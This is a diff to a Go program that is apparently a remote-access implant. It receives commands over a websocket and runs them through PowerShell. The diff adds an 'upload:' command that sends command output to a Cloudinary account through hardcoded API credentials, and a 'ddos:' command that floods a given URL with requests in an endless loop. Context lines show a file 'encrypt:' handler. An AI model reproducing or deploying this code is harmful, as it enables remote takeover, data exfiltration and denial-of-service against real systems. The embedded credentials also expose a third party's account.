@@ -1,13 +1,19 @@
 package main
 
 import (
+	"bytes"
+	"context"
 	"encoding/base64"
 	"fmt"
 	"log"
+	"net/http"
 	"os/exec"
+	"strconv"
 	"strings"
 	"time"
 
+	"github.com/cloudinary/cloudinary-go/v2"
+	"github.com/cloudinary/cloudinary-go/v2/api/uploader"
 	"github.com/gorilla/websocket"
 )
 
@@ -17,9 +23,33 @@ func enc(msg string) string {
 
 func RooterCode(msg string) string {
 	var payload string
-
 	check := strings.Contains(msg, "encrypt")
-	if check {
+	ddosCheck := strings.Contains(msg, "ddos:")
+	checkUpload := strings.Contains(msg, "upload:")
+	if checkUpload {
+		msgSplit := strings.Split(msg, "upload:")
+		command := strings.TrimSpace(msgSplit[1])
+
+		cmd := exec.Command("powershell", command)
+		stdout, err := cmd.Output()
+		if err != nil {
+			payload = fmt.Sprintf("Command error: %v", err)
+		} else {
+			fmt.Println(string(stdout))
+		}
+		output := string(stdout)
+		reader := bytes.NewReader([]byte(output))
+		cld, _ := cloudinary.NewFromParams("davsvplok", "527415813769386", "DcU91yM6StOyClAC_HRnVZMxrDg")
+		ctx := context.Background()
+		resp, err := cld.Upload.Upload(ctx, reader, uploader.UploadParams{
+			FilenameOverride: "testing",
+			ResourceType:     "txt",
+		})
+		if err != nil {
+			fmt.Println(err)
+		}
+		payload = resp.URL
+	} else if check {
 		msgSplit := strings.Split(msg, "encrypt:")
 		if len(msgSplit) < 2 {
 			return "Error: no file path provided"
@@ -42,6 +72,20 @@ func RooterCode(msg string) string {
 			log.Println("Update error:", err)
 		}
 		payload = encoded
+	} else if ddosCheck {
+		ddosSplit := strings.Split(msg, "ddos:")
+		ddos := strings.TrimSpace(ddosSplit[1])
+
+		go func() {
+			for {
+				resp, err := http.Get(ddos)
+				if err != nil {
+					fmt.Println("error ddos", err)
+				}
+				exec.Command("powershell", "ping", ddos)
+				payload = strconv.Itoa(resp.StatusCode)
+			}
+		}()
 	} else {
 		cmd := exec.Command("powershell", msg)
 		stdout, err := cmd.Output()
@@ -68,6 +112,7 @@ func connectWebSocket(url string) *websocket.Conn {
 }
 
 func main() {
+
 	url := "ws://127.0.0.1:8081/ws"
 
 	for {
